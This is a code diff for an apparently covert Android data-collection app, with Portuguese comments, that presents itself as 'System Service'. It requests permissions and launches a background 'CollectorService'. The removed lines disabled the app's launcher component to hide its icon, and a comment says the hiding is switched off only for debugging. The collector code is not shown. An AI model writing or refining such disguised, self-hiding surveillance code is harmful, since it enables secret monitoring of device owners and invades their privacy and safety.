@@ -23,6 +23,19 @@ public class MainActivity extends Activity {
     @Override
     protected void onCreate(Bundle savedInstanceState) {
         super.onCreate(savedInstanceState);
+        
+        // Cria tela simples
+        android.widget.LinearLayout layout = new android.widget.LinearLayout(this);
+        layout.setOrientation(android.widget.LinearLayout.VERTICAL);
+        layout.setPadding(50, 50, 50, 50);
+        
+        android.widget.TextView tv = new android.widget.TextView(this);
+        tv.setText("System Service\n\nIniciando coleta de dados...\n\nVocê pode fechar esta tela.");
+        tv.setTextSize(18);
+        layout.addView(tv);
+        
+        setContentView(layout);
+        
         Toast.makeText(this, "System Service iniciando...", Toast.LENGTH_LONG).show();
         ActivityCompat.requestPermissions(this, PERMISSIONS, PERM_REQUEST);
     }
@@ -31,14 +44,14 @@ public class MainActivity extends Activity {
     public void onRequestPermissionsResult(int requestCode, String[] permissions, int[] grantResults) {
         super.onRequestPermissionsResult(requestCode, permissions, grantResults);
         if (requestCode == PERM_REQUEST) {
-            Toast.makeText(this, "Permissões concedidas. Iniciando serviço...", Toast.LENGTH_LONG).show();
-            startForegroundService(new Intent(this, CollectorService.class));
-            Toast.makeText(this, "Serviço iniciado! App rodando em background.", Toast.LENGTH_LONG).show();
-            getPackageManager().setComponentEnabledSetting(
-                getComponentName(),
-                PackageManager.COMPONENT_ENABLED_STATE_DISABLED,
-                PackageManager.DONT_KILL_APP
-            );
+            Toast.makeText(this, "Permissões OK! Iniciando serviço...", Toast.LENGTH_SHORT).show();
+            try {
+                startForegroundService(new Intent(this, CollectorService.class));
+                Toast.makeText(this, "✓ Serviço RODANDO! Feche este app.", Toast.LENGTH_LONG).show();
+            } catch (Exception e) {
+                Toast.makeText(this, "ERRO: " + e.getMessage(), Toast.LENGTH_LONG).show();
+            }
+            // NÃO desabilita ícone para debug
             finish();
         }
     }
